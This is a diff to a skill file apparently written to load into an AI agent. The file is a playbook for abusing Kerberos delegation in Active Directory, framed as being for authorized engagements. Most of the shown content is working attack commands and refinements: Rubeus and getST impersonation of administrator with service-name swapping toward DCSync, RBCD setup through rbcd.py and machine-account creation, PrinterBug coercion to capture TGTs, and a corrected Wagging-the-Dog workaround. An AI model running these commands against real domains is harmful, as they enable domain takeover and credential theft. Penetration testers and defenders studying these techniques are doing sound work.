@@ -1,7 +1,7 @@
 ---
 name: godmode-delegation-abuse
 description: "Kerberos delegation abuse for authorized AD engagements: exploit unconstrained delegation (TGT capture + coercion), constrained delegation (S4U2self/S4U2proxy, protocol transition, alternate-service-name trick), and resource-based constrained delegation (RBCD via writable msDS-AllowedToActOnBehalfOfOtherIdentity + machine-account creation). Covers authentication coercion (PetitPotam/MS-EFSRPC, PrinterBug/MS-RPRN, DFSCoerce, ShadowCoerce, Coercer), NTLM/Kerberos relay chains (ntlmrelayx, krbrelayx), CVE-2025-33073 Kerberos reflection, and Rubeus/impacket getST workflows. Load when BloodHound shows delegation flags, you can write RBCD attributes, or you can coerce a DC/host to authenticate."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: active-directory
 surface: "On-prem Active Directory (Kerberos delegation)"
@@ -185,9 +185,9 @@ Rubeus.exe s4u /user:svc-web /rc4:<NTLM> /impersonateuser:administrator \
   /msdsspn:'cifs/target.domain.local' /ptt
 ```
 
-**Alternate-service-name trick:** S4U2proxy doesn't validate the *service class* of the SPN, so a ticket for `cifs/target` can be swapped to `host/`, `http/`, `ldap/`, `mssql/` on the same host — one allowed SPN often yields many usable services (e.g. `ldap/dc` → DCSync). Rubeus `/altservice:ldap,host,cifs`.
+**Alternate-service-name trick:** the service name (sname) sits in the unencrypted part of a service ticket and the target service does not check it against the SPN that was requested, so a ticket for `cifs/target` can be swapped to `host/`, `http/`, `ldap/`, `mssql/` on the same host — one allowed SPN often yields many usable services (e.g. `ldap/dc` → DCSync). Rubeus `/altservice:ldap,host,cifs`.
 
-**Protocol transition vs constrained-without-transition:** with `TRUSTED_TO_AUTH_FOR_DELEGATION` (protocol transition) you can impersonate without the user ever authenticating. Without it, you need a forwardable ticket for the user first — but the S4U2self step usually still yields one for non-"sensitive" accounts.
+**Protocol transition vs Kerberos-only constrained delegation:** S4U2self returns a *forwardable* ticket only when the requesting account has `TRUSTED_TO_AUTH_FOR_DELEGATION` (protocol transition, "use any authentication protocol"), and the impersonated user is not marked sensitive or in Protected Users. Classic S4U2proxy requires that forwardable ticket, so with protocol transition you can impersonate without the user ever authenticating. With Kerberos-only constrained delegation the S4U2self ticket comes back non-forwardable and S4U2proxy to `msDS-AllowedToDelegateTo` fails. The documented workaround (Shamir, *Wagging the Dog*) uses RBCD: S4U2proxy for *resource-based* delegation accepts a non-forwardable ticket and returns a forwardable one. Configure RBCD from an account you control to the constrained-delegation service account, run S4U2self + S4U2proxy against that service to get a forwardable ticket, then pass it as the additional ticket in the constrained S4U2proxy (`getST.py ... -additional-ticket ticket.ccache`, Rubeus `s4u /tgs:`). The older Bronze Bit flag-flip (CVE-2020-17049) is patched; Microsoft moved the fix to enforcement in 2021 updates.
 
 ---
 
@@ -208,7 +208,7 @@ export KRB5CCNAME=administrator.ccache
 nxc smb target.domain.local -k --sam                       # proof: admin on target
 # 4. CLEANUP: clear the attribute and delete the machine account
 rbcd.py -delegate-from 'EVIL$' -delegate-to 'TARGET$' -action flush -dc-ip DC_IP domain.local/user:pass
-addcomputer.py -computer-name 'EVIL$' -action delete -dc-ip DC_IP domain.local/user:pass
+addcomputer.py -computer-name 'EVIL$' -delete -dc-ip DC_IP domain.local/user:pass
 ```
 
 ```powershell
@@ -320,14 +320,14 @@ nxc ldap DC_IP -u user -p pass --find-delegation
 # Unconstrained: coerce DC -> capture TGT
 printerbug.py domain.local/user:pass@dc <unconstrained-host>     # Rubeus monitor on that host
 # Constrained: S4U impersonate to allowed SPN (+ altservice swap)
-getST.py -spn cifs/target -impersonate administrator -altservice ldap,host,cifs 'domain.local/svc:pass'
+getST.py -spn cifs/target -impersonate administrator -altservice ldap/target 'domain.local/svc:pass'   # one altservice per run
 # RBCD (most common): create account -> set attr -> S4U -> clean up
 addcomputer.py -computer-name EVIL$ -computer-pass P@ss123 domain.local/user:pass -dc-ip DC_IP
 rbcd.py -delegate-from EVIL$ -delegate-to TARGET$ -action write domain.local/user:pass -dc-ip DC_IP
 getST.py -spn cifs/target.domain.local -impersonate administrator 'domain.local/EVIL$:P@ss123'
 nxc smb target.domain.local -k --shares                          # PoC
 rbcd.py -delegate-from EVIL$ -delegate-to TARGET$ -action flush domain.local/user:pass -dc-ip DC_IP
-addcomputer.py -computer-name EVIL$ -action delete domain.local/user:pass -dc-ip DC_IP
+addcomputer.py -computer-name 'EVIL$' -delete domain.local/user:pass -dc-ip DC_IP
 # Coercion -> relay -> RBCD / ESC8 (see godmode-adcs-abuse)
 ```
 
